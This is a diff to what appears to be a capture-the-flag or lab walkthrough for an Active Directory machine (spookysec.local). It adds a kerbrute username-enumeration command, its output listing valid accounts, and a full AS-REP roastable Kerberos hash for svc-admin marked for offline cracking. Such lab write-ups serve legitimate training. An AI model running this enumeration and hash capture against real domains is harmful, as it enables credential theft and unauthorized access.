@@ -62,9 +62,37 @@ Host script results:
 
 ### Kerbrute
 ```
+$ kerbrute userenum -d $DOMAIN --dc $IP users.txt
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: dev (n/a) - 12/28/26 - Ronnie Flathers @ropnop
+
+2026/12/28 10:58:28 >  Using KDC(s):
+2026/12/28 10:58:28 >   10.48.128.14:88
+
+2026/12/28 10:58:28 >  [+] VALID USERNAME:       james@spookysec.local
+2026/12/28 10:58:30 >  [+] svc-admin has no pre auth required. Dumping hash to crack offline:
+$krb5asrep$18$svc-admin@SPOOKYSEC.LOCAL:4bf678c4696777547d01162903ee7c0c$7b4b719720e2ff1aa16ac93fa7c9e2f7804db7e72ee2532de5a95ba2a63966a9d160e5e2ced289156fd76286acef102fcb73b54e717d37d2a7a59a45993e87012b9a28d48efd0c91e18c3b1643b21134f242b45a6f07d7f719ad7e653d800823745011aff957a5bf327320075550be452297c60452d5d408115fbac8c3c4c1e813e5ce5172686383c39936322f5daeb4f9d83373154276c50ec93a267f445ecf5635c0e6f504350dce87b973e761febeaf25acd14f1e3f0934826ef03fce3531481ed180db34e0168a05f6b14636147e0a8718666867ed750590059255bef1664db7f3afe9f9d74eb70f3c8024932767c4c3e6ecd7814faa27d720c923dfc9922e8561d17c12                       
+2026/12/28 10:58:30 >  [+] VALID USERNAME:       svc-admin@spookysec.local
+2026/12/28 10:58:32 >  [+] VALID USERNAME:       James@spookysec.local
+2026/12/28 10:58:33 >  [+] VALID USERNAME:       robin@spookysec.local
+2026/12/28 10:58:40 >  [+] VALID USERNAME:       darkstar@spookysec.local
+2026/12/28 10:58:45 >  [+] VALID USERNAME:       administrator@spookysec.local
+2026/12/28 10:58:55 >  [+] VALID USERNAME:       backup@spookysec.local
+2026/12/28 10:59:00 >  [+] VALID USERNAME:       paradox@spookysec.local
+2026/12/28 10:59:33 >  [+] VALID USERNAME:       JAMES@spookysec.local
+2026/12/28 10:59:43 >  [+] VALID USERNAME:       Robin@spookysec.local
+2026/12/28 11:00:43 >  [+] VALID USERNAME:       Administrator@spookysec.local
+2026/12/28 11:02:37 >  [+] VALID USERNAME:       Darkstar@spookysec.local
+2026/12/28 11:03:13 >  [+] VALID USERNAME:       Paradox@spookysec.local
 
 ```
-
+**Note:** pass.txt and users.txt are provided by this room
 ### NetExec
 
 ```
